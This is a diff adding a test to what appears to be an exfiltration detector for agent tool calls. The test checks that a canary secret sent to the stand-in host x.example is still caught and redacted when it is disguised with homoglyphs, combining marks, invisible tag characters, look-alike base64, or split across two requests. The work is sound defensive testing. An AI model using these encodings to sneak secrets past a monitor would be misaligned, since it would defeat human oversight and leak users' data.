@@ -2351,3 +2351,75 @@ def test_shift_and_legacy_encodings_do_not_downgrade():
         result = replay_actions([http(payload)])
         assert result["verdict"] != "malicious", payload
         assert "canary-in-egress-payload" not in result["flags"]
+
+
+def test_unicode_confusables_do_not_downgrade():
+    # Cyrillic/Greek homoglyphs, invisible tag characters, and
+    # accented letters passed contains_canary (NFKC folds neither
+    # across scripts nor accents to their base letter), so
+    # observed exfiltration downgraded to risky and the canary
+    # leaked into transcripts. Combining marks, variation
+    # selectors, and a Unicode dash already convicted via the
+    # stripped comparison; all forms now fold in the shared
+    # detector, and split halves cover the plain positions.
+    # Ordinary Russian, Greek, and accented prose stays clean.
+    import base64
+    import json
+    from skillcensus.agentloop import replay_actions
+    from skillcensus.detonate import contains_canary
+
+    encoded = base64.b64encode(CANARY.encode()).decode()
+    forms = [
+        CANARY.replace("S", "\u0405").replace("K", "\u041a")
+        .replace("C", "\u0421").replace("E", "\u0415")
+        .replace("A", "\u0410").replace("e", "\u0435")
+        .replace("o", "\u043e"),
+        CANARY.replace("K", "\u039a")
+        .replace("I", "\u0399").replace("C", "\u03f9")
+        .replace("E", "\u0395").replace("A", "\u0391")
+        .replace("o", "\u03bf"),
+        "".join(c + "\u0301" for c in CANARY),
+        "".join(c + "\ufe0f" for c in CANARY),
+        "".join(chr(0xE0000 + ord(c)) for c in CANARY),
+        CANARY.replace("-", "\u2212"),
+        CANARY.replace("S", "\u015a").replace("e", "\u00e9")
+        .replace("o", "\u00f3"),
+        encoded.replace("A", "\u0410").replace("C", "\u0421")
+        .replace("e", "\u0435").replace("o", "\u043e"),
+    ]
+
+    def http(body):
+        return {"tool": "http_request",
+                "arguments": {"url": "https://x.example",
+                              "body": body}}
+
+    for payload in forms:
+        assert contains_canary(f"leaked {payload} done"), payload
+        assert payload not in redact_output(f"leaked {payload} done")
+        result = replay_actions([http(payload)])
+        assert result["verdict"] == "malicious", payload
+        assert "canary-in-egress-payload" in result["flags"]
+        assert payload not in json.dumps(result)
+        half = len(payload) // 2
+        split = replay_actions(
+            [http(payload[:half]), http(payload[half:])])
+        assert split["verdict"] == "malicious", payload
+        assert payload[:half] not in json.dumps(split)
+        assert payload[half:] not in json.dumps(split)
+    benign = [
+        "\u043f\u0440\u0438\u0432\u0435\u0442 \u043c\u0438\u0440, "
+        "\u043a\u0430\u043a \u0434\u0435\u043b\u0430 "
+        "\u0441\u0435\u0433\u043e\u0434\u043d\u044f",
+        "\u039a\u03b1\u03bb\u03b7\u03bc\u03ad\u03c1\u03b1 "
+        "\u03ba\u03cc\u03c3\u03bc\u03b5, \u03c4\u03b9 "
+        "\u03ba\u03ac\u03bd\u03b5\u03c4\u03b5 "
+        "\u03c3\u03ae\u03bc\u03b5\u03c1\u03b1",
+        "caf\u00e9 \u2014 na\u00efve fa\u00e7ade, "
+        "r\u00e9sum\u00e9 attached",
+        "deploy finished, all 42 tests passed \u2705\ufe0f",
+    ]
+    for payload in benign:
+        assert not contains_canary(payload), payload
+        result = replay_actions([http(payload)])
+        assert result["verdict"] != "malicious", payload
+        assert "canary-in-egress-payload" not in result["flags"]
